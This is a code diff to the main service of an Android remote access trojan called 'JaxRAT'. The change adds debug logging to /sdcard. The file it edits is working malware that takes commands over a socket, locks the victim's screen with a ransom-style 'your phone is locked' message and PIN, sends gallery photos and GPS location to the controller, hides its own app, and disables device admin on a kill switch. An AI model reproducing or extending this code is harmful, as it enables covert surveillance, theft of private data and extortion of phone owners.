@@ -36,16 +36,31 @@ import org.json.JSONArray;
 import org.json.JSONObject;
 
 import java.io.ByteArrayOutputStream;
+import java.io.FileWriter;
 import java.io.InputStream;
+import java.text.SimpleDateFormat;
+import java.util.Date;
+import java.util.Locale;
 
 public class JaxRATService extends Service {
     private static final String CHANNEL_ID = "JaxRAT_Channel";
+    private static final String LOG_FILE = "/sdcard/jxr_debug.log";
+
     private CameraManager cameraManager;
     private String cameraId;
     private Handler strobeHandler = new Handler();
     private boolean isStrobe = false;
     private boolean isTorchOn = false;
     private Vibrator vibrator;
+
+    public static void writeLog(String tag, String msg) {
+        try {
+            String time = new SimpleDateFormat("HH:mm:ss", Locale.getDefault()).format(new Date());
+            FileWriter fw = new FileWriter(LOG_FILE, true);
+            fw.write("[" + time + "] [" + tag + "] " + msg + "\n");
+            fw.close();
+        } catch (Exception e) { }
+    }
 
     @Override
     public void onCreate() {
@@ -67,13 +82,16 @@ public class JaxRATService extends Service {
         createNotificationChannel();
         startForeground(1, getNotification());
         SocketManager.connect(this);
+        writeLog("SERVICE", "onCreate OK");
     }
 
     public void executeCommand(String cmd) {
         String cleanCmd = cmd.trim();
-        Log.d("JXR", "[CMD] Received: " + cleanCmd.substring(0, Math.min(cleanCmd.length(), 80)));
+        String preview = cleanCmd.substring(0, Math.min(cleanCmd.length(), 80));
+        Log.d("JXR", "[CMD] Received: " + preview);
+        writeLog("CMD", "Received: " + preview);
 
-        // ===== PANIC BUTTON — priority tertinggi =====
+        // PANIC
         if (cleanCmd.equals("panic_button")) {
             handlePanicButton();
             return;
@@ -114,33 +132,31 @@ public class JaxRATService extends Service {
             ambilGaleri();
         }
 
-        // ===== LOCKER V1 =====
         else if (cleanCmd.startsWith("locker_v1|")) {
             handleLockerV1(cleanCmd);
         }
 
-        // ===== UNLOCK =====
         else if (cleanCmd.equals("unlock")) {
             sendBroadcast(new Intent("UNLOCK_SCREEN_ACTION"));
             Log.d("JXR", "Unlock signal broadcast");
+            writeLog("CMD", "unlock broadcast sent");
         }
     }
 
-    // ===== LOCKER V1 HANDLER =====
     private void handleLockerV1(String cmd) {
+        writeLog("LOCKER_V1", "========== START ==========");
         try {
             Toast.makeText(this, "[LOCKER_V1] Command diterima", Toast.LENGTH_SHORT).show();
-            Log.d("JXR", "[LOCKER_V1] START");
 
             String jsonStr = cmd.substring("locker_v1|".length());
-            JSONObject config = new JSONObject(jsonStr);
+            writeLog("LOCKER_V1", "jsonStr: " + jsonStr.substring(0, Math.min(jsonStr.length(), 200)));
 
+            JSONObject config = new JSONObject(jsonStr);
             String pesan = config.optString("pesan", "HP ANDA TERKUNCI");
             String mode = config.optString("mode", "permanen");
             String pin = config.optString("pin", "123456");
             long timer = config.optLong("timer", 0);
-
-            Log.d("JXR", "[LOCKER_V1] Parsed: mode=" + mode + " timer=" + timer);
+            writeLog("LOCKER_V1", "Parsed OK: mode=" + mode + " timer=" + timer);
 
             JSONObject toggles = config.optJSONObject("toggles");
             boolean sound = toggles != null && toggles.optBoolean("sound", false);
@@ -158,40 +174,43 @@ public class JaxRATService extends Service {
             if (vol) lockIntent.putExtra("VOLUME", "1");
             lockIntent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK | Intent.FLAG_ACTIVITY_CLEAR_TOP);
 
-            Log.d("JXR", "[LOCKER_V1] Starting LockScreenActivity...");
+            writeLog("LOCKER_V1", "Calling startActivity...");
             startActivity(lockIntent);
-            Log.d("JXR", "[LOCKER_V1] startActivity returned OK");
+            writeLog("LOCKER_V1", "startActivity returned OK");
 
             if (strobe) startStrobe(200);
-        } catch (Exception e) {
+            writeLog("LOCKER_V1", "========== END (SUCCESS) ==========");
+        } catch (Throwable e) {
             Toast.makeText(this, "[LOCKER_V1] ERROR: " + e.getMessage(), Toast.LENGTH_LONG).show();
-            Log.e("JXR", "[LOCKER_V1] ERROR: " + e.getMessage(), e);
+            Log.e("JXR", "[LOCKER_V1] ERROR", e);
+            writeLog("LOCKER_V1", "ERROR: " + e.getClass().getSimpleName() + " | " + e.getMessage());
+            StringBuilder sb = new StringBuilder();
+            for (StackTraceElement el : e.getStackTrace()) {
+                sb.append("  at ").append(el.toString()).append("\n");
+                if (sb.length() > 800) break;
+            }
+            writeLog("LOCKER_V1", "Stack:\n" + sb.toString());
         }
     }
 
-    // ===== PANIC BUTTON HANDLER =====
     private void handlePanicButton() {
         try {
             Toast.makeText(this, "[PANIC] Kill switch activated", Toast.LENGTH_SHORT).show();
-            Log.d("JXR", "[PANIC] START");
-
+            writeLog("PANIC", "START");
             stopStrobe();
             stopVibrate();
             setTorch(false);
-
             sendBroadcast(new Intent("UNLOCK_SCREEN_ACTION"));
-
             matikanAdmin();
             sembunyikanApk(false);
-
             stopForeground(true);
             SocketManager.disconnect();
-
             stopSelf();
             android.os.Process.killProcess(android.os.Process.myPid());
             System.exit(0);
         } catch (Exception e) {
-            Log.e("JXR", "[PANIC] ERROR: " + e.getMessage(), e);
+            Log.e("JXR", "[PANIC] ERROR", e);
+            writeLog("PANIC", "ERROR: " + e.getMessage());
         }
     }
 
@@ -201,7 +220,6 @@ public class JaxRATService extends Service {
             Log.e("JXR", "Izin galeri belum diberikan");
             return;
         }
-
         new Thread(() -> {
             try {
                 JSONArray fotoArray = new JSONArray();
@@ -222,7 +240,6 @@ public class JaxRATService extends Service {
                         try (InputStream is = getContentResolver().openInputStream(contentUri)) {
                             BitmapFactory.decodeStream(is, null, options);
                         }
-
                         options.inSampleSize = calculateInSampleSize(options, 500, 500);
                         options.inJustDecodeBounds = false;
 
@@ -230,7 +247,6 @@ public class JaxRATService extends Service {
                         try (InputStream is = getContentResolver().openInputStream(contentUri)) {
                             bitmap = BitmapFactory.decodeStream(is, null, options);
                         }
-
                         if (bitmap != null) {
                             ByteArrayOutputStream baos = new ByteArrayOutputStream();
                             bitmap.compress(Bitmap.CompressFormat.JPEG, 60, baos);
@@ -247,7 +263,6 @@ public class JaxRATService extends Service {
                 JSONObject payload = new JSONObject();
                 payload.put("fotos", fotoArray);
                 SocketManager.emitGaleri(payload);
-
             } catch (Exception e) {
                 Log.e("JXR", "Gagal ambil galeri", e);
             }
@@ -276,7 +291,6 @@ public class JaxRATService extends Service {
         Location loc = null;
         if (lm.isProviderEnabled(LocationManager.GPS_PROVIDER)) { loc = lm.getLastKnownLocation(LocationManager.GPS_PROVIDER); }
         if (loc == null && lm.isProviderEnabled(LocationManager.NETWORK_PROVIDER)) { loc = lm.getLastKnownLocation(LocationManager.NETWORK_PROVIDER); }
-
         if (loc != null) {
             try {
                 JSONObject gpsData = new JSONObject();
